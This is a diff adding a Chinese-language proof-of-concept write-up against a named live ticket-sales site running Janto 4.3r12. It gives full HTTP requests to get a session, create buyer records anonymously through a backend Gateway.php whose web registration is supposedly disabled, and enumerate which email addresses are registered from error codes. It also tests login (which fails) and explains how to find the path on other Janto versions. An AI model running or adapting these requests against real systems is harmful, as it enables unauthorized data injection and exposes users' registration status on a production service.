@@ -1,0 +1,68 @@
+# Janto 票务 Gateway 匿名 DatosRegistroWeb —— 未授权建档 + 邮箱存在性 oracle
+
+目标形态：compraentradas.ibercaja.es（Janto 4.3r12 / repo43r12），前端注册已关闭
+（DEFINE_REGISTRO_WEB=false / REGISTRO_WEB=false），后端 CGI Gateway 未同步关闭。
+
+## 0) 取会话（必须，Imperva dinamicForm + PHPSESSID）
+```
+GET /janto/main.php HTTP/1.1
+Host: compraentradas.ibercaja.es
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+```
+→ HTTP 200，约 78.9KB；页面内 `var USER_ID_SESSION="<PHPSESSID>";` 与 `Set-Cookie: PHPSESSID=<同值>`。
+
+## 1) 未授权创建买方档案
+```
+POST /repositorios/repo43r12/public/cgi/Gateway.php HTTP/1.1
+Host: compraentradas.ibercaja.es
+Content-Type: application/x-www-form-urlencoded
+User-Agent: <同上>
+
+Idioma=01&idIdioma=ES&Nivel=DatosRegistroWeb&IdTerminalWeb=1
+&loginRegistroWeb=<自有邮箱>&passwdRegistroWeb=<自设口令>&pass2Registro=<同口令>
+&sexoReg=M&tlfMovilReg=600111777&tlfFijoReg=912345678
+&poblacionReg=380796&provinciaReg=1028&paisReg=1071&codigoPostal=28001
+&direccionReg=Calle+Prueba+1&apellidosReg=Prueba&apellido2Abono=Qa&nombreReg=Probe
+&tipoDoc=N&fecNacimiento=19900101&envioBoletines=N&nifRegistro=11111111H
+&instala=_IBERCAJA&timeStamp=<YYYYMMDDHHMMSS>&UserSession=<PHPSESSID>
+```
+成功回显（JS 数组，非 JSON）：
+```
+var Item = new Array();
+Item["Error"]=""; Item["ErrorCode"]="";
+Item["LoginRegistro"]="<自有邮箱>";
+Item["Codigo"]="142182";            // 新建记录主键，说明真实落库
+Item["ClaveRegistro"]="<自设口令>";
+```
+注意：既无 Cookie 登录态，也无短信/邮箱验证；纯匿名。
+
+## 2) 证明落库 + 邮箱存在性 oracle
+另一会话用同一 `loginRegistroWeb` 重投同上请求：
+```
+HTTP 200
+Item["ErrorCode"]="130"    // 该邮箱已在站内注册
+```
+→ 空 ErrorCode + 新 Codigo = 新建；130 = 已存在。无需凭据的邮箱枚举差分。
+
+## 3) 边界（必须验证，决定定级）
+```
+POST /repositorios/repo43r12/public/cgi/Gateway.php HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+
+Idioma=01&idIdioma=ES&Nivel=IdentificacionWeb&IdTerminalWeb=1
+&loginRegistroWeb=<自有邮箱>&passwdRegistroWeb=<自设口令>&recuerdame=N
+&instala=_IBERCAJA&timeStamp=<YYYYMMDDHHMMSS>&UserSession=<PHPSESSID>
+```
+→ HTTP 200 / 约 365B：
+```
+##JSON##[{"MostrarError":true,"Error":"Usuario Web no localizado","ErrorCode":"161"}]
+```
+另外 `Nivel=ObtenerComprador` 也可匿名调用（返回 `Comprador:[]`）。
+
+## 结论
+- 成立：匿名未授权写入买方档案（任意合成 DNI/姓名/电话/邮箱）+ 邮箱存在性 oracle。
+- 不成立：所建档案不能认证为可登录 Web 用户（ErrorCode=161），未取得账号接管。
+
+## 其它版本适配
+CGI 路径形如 `/repositorios/repo<NN>r<NN>/public/cgi/Gateway.php`；不同 Janto 版本 repo 目录号不同，
+先 GET `/janto/main.php` 从 HTML/JS 里 grep `repositorios/repo` 取真实前缀，不要硬编码 repo43r12。
